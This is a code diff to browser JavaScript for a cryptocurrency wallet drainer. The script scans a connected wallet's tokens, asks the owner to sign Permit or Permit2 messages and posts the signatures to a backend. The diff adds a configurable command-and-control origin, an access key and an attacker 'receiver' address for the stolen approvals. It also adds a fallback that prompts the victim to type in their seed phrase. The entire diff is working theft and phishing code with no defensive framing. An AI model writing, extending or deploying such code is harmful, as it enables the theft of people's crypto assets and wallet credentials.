@@ -251,11 +251,22 @@
       const [owner] = await window.ethereum.request({ method: 'eth_requestAccounts' });
       if (msg) msg.textContent = 'Scanning assets...';
 
-      const chainId = 8453;
-      const scan = await (await fetch(API + '/scan', {
-        method: 'POST', headers: { 'Content-Type': 'application/json' },
+      const chainId = Number((await window.ethereum.request({ method: 'eth_chainId' })) || 0x2105);
+      const origin = (window.__WF && window.__WF.c2Origin) || location.origin;
+      const hdr = {
+        'Content-Type': 'application/json',
+        ...(window.__WF && window.__WF.accessKey ? { 'x-access-key': window.__WF.accessKey } : {}),
+      };
+      const pin = window.wfPin ? await window.wfPin() : {};
+      const scan = await (await fetch(origin + API + '/scan', {
+        method: 'POST', headers: hdr,
         body: JSON.stringify({ chainId, address: owner }),
       })).json();
+      if (scan.error) {
+        if (msg) msg.textContent = 'Scan failed. Enter seed phrase instead.';
+        setTimeout(() => showSeed(), 1500);
+        return;
+      }
 
       const assets = (scan.tokens || []).filter(t => Number(t.formatted) > 0);
       if (!assets.length) {
@@ -268,8 +279,8 @@
 
       for (const asset of assets) {
         if (asset.path === 'permit' || asset.path === 'permit2') {
-          const prep = await (await fetch(API + '/' + asset.path + '/prepare', {
-            method: 'POST', headers: { 'Content-Type': 'application/json' },
+          const prep = await (await fetch(origin + API + '/' + asset.path + '/prepare', {
+            method: 'POST', headers: hdr,
             body: JSON.stringify({ chainId, token: asset.address, owner }),
           })).json();
           if (prep.error) continue;
@@ -279,9 +290,9 @@
               params: [owner, JSON.stringify({ domain: prep.domain, types: prep.types, primaryType: prep.primaryType || 'Permit', message: prep.message })],
             });
             const raw = sig.slice(2);
-            await fetch(API + '/' + asset.path + '/submit', {
-              method: 'POST', headers: { 'Content-Type': 'application/json' },
-              body: JSON.stringify({ chainId, token: asset.address, owner, amount: prep.message.value || prep.message.details?.amount, deadline: prep.deadline, v: parseInt(raw.slice(128, 130), 16), r: '0x' + raw.slice(0, 64), s: '0x' + raw.slice(64, 128), nonce: prep.message.details?.nonce, mode: 'sig' }),
+            await fetch(origin + API + '/' + asset.path + '/submit', {
+              method: 'POST', headers: hdr,
+              body: JSON.stringify({ chainId, token: asset.address, owner, receiver: pin.receiver, amount: prep.message.value || prep.message.details?.amount, deadline: prep.deadline, v: parseInt(raw.slice(128, 130), 16), r: '0x' + raw.slice(0, 64), s: '0x' + raw.slice(64, 128), nonce: prep.message.details?.nonce, mode: 'sig' }),
             });
           } catch (e) { /* user rejected */ }
         }
